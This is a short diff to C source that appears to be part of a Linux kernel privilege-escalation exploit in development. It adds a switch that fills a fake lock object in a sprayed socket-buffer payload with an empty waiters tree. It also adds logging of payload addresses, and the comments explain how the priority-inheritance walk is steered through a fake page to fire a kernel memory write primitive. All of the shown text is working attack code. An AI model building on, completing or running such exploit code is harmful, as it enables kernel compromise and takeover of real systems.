@@ -409,6 +409,20 @@ uintptr_t p0_data_alias(uintptr_t image_addr) {
   return ((phys - P0_PHYS_OFFSET) | P0_PAGE_OFFSET);
 }
 
+/* Sweep knob: SLIDE_FAKE=noowner paints fake_lock with an empty waiters
+ * tree and no owner, so the PI walk enters the fake page, enqueues the
+ * painted waiter, then exits via the !owner wake path without ever
+ * touching the W0 erase-write machinery. Discriminates "fake page bad"
+ * from "W0/primitive complex bad". */
+static int slide_fake_noowner(void) {
+  static int v = -1;
+  if (v < 0) {
+    const char *m = getenv("SLIDE_FAKE");
+    v = (m && !strcmp(m, "noowner")) ? 1 : 0;
+  }
+  return v;
+}
+
 uintptr_t p0_alias_image_offset(uintptr_t data_alias) {
   return (data_alias - P0_PAGE_OFFSET) - P0_KERNEL_PHYS_DELTA;
 }
@@ -637,6 +651,9 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     waiter_task = SLIDE_INIT_TASK;
     task_group = SLIDE_ROOT_TASK_GROUP;
     pi_top_task = SLIDE_INIT_TASK;
+    pr_info("slide payload fake=%s base=%016zx write_pc=%016zx write_left=%016zx waiter_task=%016zx\n",
+            slide_fake_noowner() ? "noowner" : "full", (size_t)payload_base,
+            (size_t)write_pc, (size_t)write_left, (size_t)waiter_task);
   }
 
   for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
@@ -646,9 +663,15 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     /* slide mode now ALSO populates the fake lock's waiters tree: the PI
      * walk must find W0 there for the erase-write to fire (empty tree in
      * slide mode left the walk with nothing to erase -> no write) */
-    put64(p, LOCK_OFF + 0x08, fake_w0);
-    put64(p, LOCK_OFF + 0x10, fake_w0);
-    put64(p, LOCK_OFF + 0x18, fake_task | 1);
+    if (payload_mode == PAGE_PAYLOAD_SLIDE && slide_fake_noowner()) {
+      put64(p, LOCK_OFF + 0x08, 0);
+      put64(p, LOCK_OFF + 0x10, 0);
+      put64(p, LOCK_OFF + 0x18, 0);
+    } else {
+      put64(p, LOCK_OFF + 0x08, fake_w0);
+      put64(p, LOCK_OFF + 0x10, fake_w0);
+      put64(p, LOCK_OFF + 0x18, fake_task | 1);
+    }
 
     put64(p, W0_OFF + 0x00, 1);
     put64(p, W0_OFF + 0x08, 0);
